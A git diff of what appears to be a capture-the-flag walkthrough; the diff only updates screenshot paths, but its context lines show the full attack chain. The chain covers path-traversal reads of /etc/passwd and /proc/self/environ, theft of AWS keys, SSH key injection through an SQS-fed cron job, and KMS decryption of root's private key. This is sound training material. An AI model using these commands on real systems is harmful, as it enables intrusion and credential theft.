@@ -52,7 +52,7 @@ $ export TARGET=<TARGET_IP>
 $ nmap -p- --min-rate 1000 $TARGET
 ```
 
-![nmap top 1000 fast scan](screenshots/nmap%20top%201000%20fast%20scan.png)
+![nmap top 1000 fast scan](./screenshots/nmap%20top%201000%20fast%20scan.png)
 
 
 Two ports: 22 and 8080. Nothing else.
@@ -61,7 +61,7 @@ Two ports: 22 and 8080. Nothing else.
 $ nmap -p 22,8080 -sV -sC $TARGET
 ```
 
-![Nmap service scan](screenshots/Nmap%20Service%20Scan.png)
+![Nmap service scan](./screenshots/Nmap%20Service%20Scan.png)
 
 
 Werkzeug 3.0.1 running Flask. Current version, no useful CVEs. SSH is also current. So this box is a logic bug, not a CVE chain. The app is called "Nyan CMS" and it looks like a file manager - the classic source of path traversal.
@@ -77,7 +77,7 @@ Two facts worth noting:
 
 Visit `http://<TARGET>:8080`.
 
-![HTTP 8080 webpage](screenshots/HTTP%208080%20Webpage.png)
+![HTTP 8080 webpage](./screenshots/HTTP%208080%20Webpage.png)
 
 
 It is a notepad. The list on the left is saved notes. Click one and you get:
@@ -92,7 +92,7 @@ That `?file=` is the attack surface. Test whether it validates paths:
 http://<TARGET>:8080/editor?file=../../../../etc/passwd
 ```
 
-![LFI showing /etc/passwd](screenshots/LFI%20showing%20passwd%20file.png)
+![LFI showing /etc/passwd](./screenshots/LFI%20showing%20passwd%20file.png)
 
 
 Full contents of `/etc/passwd`. The parameter is passed to an `open()` call without any canonicalisation. Any file the `www-data` user can read, we can read.
@@ -102,7 +102,7 @@ Two users of interest in the output:
 - `ubuntu` - default EC2 user, not useful
 - `gregor` - non-default, has a login shell, will be our pivot
 
-![Nyan editor with file read in URL](screenshots/Nyan%20Editor%20%26%20File%20Read%20in%20URL.png)
+![Nyan editor with file read in URL](./screenshots/Nyan%20Editor%20%26%20File%20Read%20in%20URL.png)
 
 
 Before moving on, start a terminal logger so every command from here is captured:
@@ -124,7 +124,7 @@ Linux exposes each process's environment block as `/proc/<pid>/environ`. The run
 http://<TARGET>:8080/editor?file=../../../../proc/self/environ
 ```
 
-![LFI showing AWS env secrets](screenshots/LFI%20showing%20AWS%20env%20secrets.png)
+![LFI showing AWS env secrets](./screenshots/LFI%20showing%20AWS%20env%20secrets.png)
 
 
 Three lines matter:
@@ -149,7 +149,7 @@ EOF
 $ chmod 600 ~/queued/notes/creds-web.txt
 ```
 
-![AWS secrets saved to local file](screenshots/AWS_Secrets%20saved%20to%20local%20file.png)
+![AWS secrets saved to local file](./screenshots/AWS_Secrets%20saved%20to%20local%20file.png)
 
 
 The reason to save them in a file rather than just copying them into the terminal is that you will use them multiple times across multiple profiles and multiple sessions. Notes lost to scrollback are worse than worthless.
@@ -173,7 +173,7 @@ $ aws sts get-caller-identity --profile web
 }
 ```
 
-![Configuring AWS web profile and verifying](screenshots/Configuring%20AWS%20web%20profile%20%26%20verifying.png)
+![Configuring AWS web profile and verifying](./screenshots/Configuring%20AWS%20web%20profile%20%26%20verifying.png)
 
 
 The ARN tells you three things: the account ID (`461451174369`), the principal type (user, not role), and the name (`web`).
@@ -218,7 +218,7 @@ Then `iam__enum_permissions`. This module tries to read the user's own IAM polic
 
 `cloudfox aws --profile web all-checks` is the natural next step. It issues every non-intrusive API call across every service in every region - 1,058 calls in total.
 
-![CloudFox web all-checks output](screenshots/Cloufox%20web%20all-checks.png)
+![CloudFox web all-checks output](./screenshots/Cloufox%20web%20all-checks.png)
 
 
 826 of those calls returned `AccessDenied`. That is because `web` is scoped to one service and one resource. Running `all-checks` against a low-privilege credential wastes 10 minutes to find out what a single targeted query would find in two seconds.
@@ -265,7 +265,7 @@ The cron script is in `/opt/report.sh`:
 http://<TARGET>:8080/editor?file=../../../../opt/report.sh
 ```
 
-![LFI reading report.sh](screenshots/LFI%20reading%20report_sh.png)
+![LFI reading report.sh](./screenshots/LFI%20reading%20report_sh.png)
 
 
 ```bash
@@ -311,7 +311,7 @@ Now the exploit is mechanical:
 $ ssh-keygen -t ed25519 -f ~/.ssh/gregor_key -N ""
 ```
 
-![Creating SSH keypair for gregor](screenshots/Creating%20SSH%20keypair%20for%20gregor.png)
+![Creating SSH keypair for gregor](./screenshots/Creating%20SSH%20keypair%20for%20gregor.png)
 
 **Alternate route** If you (like me) sent several messages and had messages choke as a result i created this script called message.py that solves this very issue. (
 The send is a small boto3 script, not a CLI one-liner. Three reasons: no shell quoting problems with the public key, reusable, and auditable. Here it is:
@@ -333,7 +333,7 @@ response = sqs.send_message(QueueUrl=QUEUE_URL, MessageBody=MESSAGE_BODY)
 print("Message sent. MessageId:", response["MessageId"])
 ```
 
-![send_message.py](screenshots/send_message%20python%20script.png)
+![send_message.py](./screenshots/send_message%20python%20script.png)
 
 
 Two details in the script matter more than they look:
@@ -345,7 +345,7 @@ Two details in the script matter more than they look:
 
 Because `report.sh` never deletes messages, any message sent during an earlier failed attempt is still in the queue. SQS is roughly FIFO - the cron job will re-read the old message first, forever, and never get to the new one.
 
-![Failed injection attempt - wrong message format](screenshots/Send%20gregor%20key%20via%20AWS%20SQS-%20Failed.png)
+![Failed injection attempt - wrong message format](./screenshots/Send%20gregor%20key%20via%20AWS%20SQS-%20Failed.png)
 
 
 That screenshot is my first attempt. It failed because I sent JSON. The message went into the queue and stayed there, blocking every retry until I purged.
@@ -376,7 +376,7 @@ $ python3 evidence/send_message.py
 Message sent. MessageId: <uuid>
 ```
 
-![Script execution](screenshots/scripts%20execution.png)
+![Script execution](./screenshots/scripts%20execution.png)
 
 
 ### Verification, done right
@@ -396,7 +396,7 @@ $ aws sqs get-queue-attributes \
 }
 ```
 
-![Watching the queue](screenshots/SQS_status_after_script_30_seconds.png)
+![Watching the queue](./screenshots/SQS_status_after_script_30_seconds.png)
 
 
 `0 / 1` means one message is currently invisible - being processed. The cron job picked it up.
@@ -423,7 +423,7 @@ Are you sure you want to continue connecting? yes
 gregor@ip-XX-XX-XX-XX:~$
 ```
 
-![Shell as gregor](screenshots/Shell%20as%20gregor%20using%20private%20key.png)
+![Shell as gregor](./screenshots/Shell%20as%20gregor%20using%20private%20key.png)
 
 
 That host-key prompt is expected on every first connection. Type `yes`.
@@ -448,7 +448,7 @@ aws_access_key_id = AKIA...
 aws_secret_access_key = ...
 ```
 
-![gregor has AWS secrets](screenshots/Gregors%20shell%20has%20aws%20secrets.png)
+![gregor has AWS secrets](./screenshots/Gregors%20shell%20has%20aws%20secrets.png)
 
 
 Back on Kali:
@@ -461,7 +461,7 @@ $ aws sts get-caller-identity --profile gregor
 }
 ```
 
-![AWS configure profile gregor](screenshots/AWS%20configure%20profile%20gregor.png)
+![AWS configure profile gregor](./screenshots/AWS%20configure%20profile%20gregor.png)
 
 
 Different IAM user. Same account. Different permissions.
@@ -491,7 +491,7 @@ $ mkdir -p ~/queued/evidence
 $ aws s3 cp s3://backups-461451174369/access.enc ~/queued/evidence/access.enc --profile gregor
 ```
 
-![gregor S3 bucket backup download](screenshots/gregor%20S3%20bucket%20backup%20data%20download.png)
+![gregor S3 bucket backup download](./screenshots/gregor%20S3%20bucket%20backup%20data%20download.png)
 
 
 Inspect the envelope before decrypting:
@@ -503,7 +503,7 @@ $ jq -r '.KeyId' evidence/access.enc
 arn:aws:kms:us-east-1:461451174369:key/<KEY_ID>
 ```
 
-![Access encoded key structure](screenshots/Access%20endoded%20key.png)
+![Access encoded key structure](./screenshots/Access%20endoded%20key.png)
 
 
 That structure - `CiphertextBlob` plus `KeyId` - is the KMS envelope. To decrypt, we need `kms:Decrypt` on that key.
@@ -524,7 +524,7 @@ $ head -1 evidence/root_key
 -----BEGIN OPENSSH PRIVATE KEY-----
 ```
 
-![KMS decryption to get root SSH key](screenshots/AWS%20KMS%20decrryption%20to%20get%20SSH%20private%20key%20of%20root.png)
+![KMS decryption to get root SSH key](./screenshots/AWS%20KMS%20decrryption%20to%20get%20SSH%20private%20key%20of%20root.png)
 
 
 Two CLI details worth memorizing:
@@ -545,7 +545,7 @@ root@ip-XX-XX-XX-XX:~# cat /root/root.txt
 f33109e01d99d64775459d1dd41d593e
 ```
 
-![Root shell and flag](screenshots/Root%20shell%20%26%20flag.png)
+![Root shell and flag](./screenshots/Root%20shell%20%26%20flag.png)
 
 
 Full compromise.
